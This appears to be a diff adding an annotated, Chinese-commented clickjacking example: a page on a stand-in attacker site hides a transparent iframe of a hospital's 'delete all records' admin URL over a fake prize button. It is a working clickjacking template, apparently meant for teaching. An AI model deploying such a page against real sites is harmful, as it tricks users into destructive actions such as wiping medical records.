@@ -1,0 +1,41 @@
+<!-- Clickjacking 攻擊範例 -->
+<!-- 攻擊者的網站 evil.com -->
+<!DOCTYPE html>
+<html>
+  <head>
+    <style>
+      .overlay {
+        position: relative;
+      }
+      .overlay iframe {
+        position: absolute;
+        top: 0;
+        left: 0;
+        width: 500px;
+        height: 300px;
+        opacity: 0; /* 完全透明，使用者看不到 */
+        z-index: 2;
+      }
+      .fake-button {
+        width: 200px;
+        height: 50px;
+        background: green;
+        color: white;
+        font-size: 18px;
+      }
+    </style>
+  </head>
+  <body>
+    <h1>恭喜你中獎了！點擊領取獎品</h1>
+    <div class="overlay">
+      <button class="fake-button">領取獎品</button>
+      <!-- 透明的 iframe 蓋在按鈕上面 -->
+      <iframe src="https://hospital.com/admin/delete-all-records"></iframe>
+    </div>
+  </body>
+</html>
+
+<!--
+使用者以為自己在點「領取獎品」
+實際上點的是診間系統裡的「刪除所有紀錄」按鈕
+-->
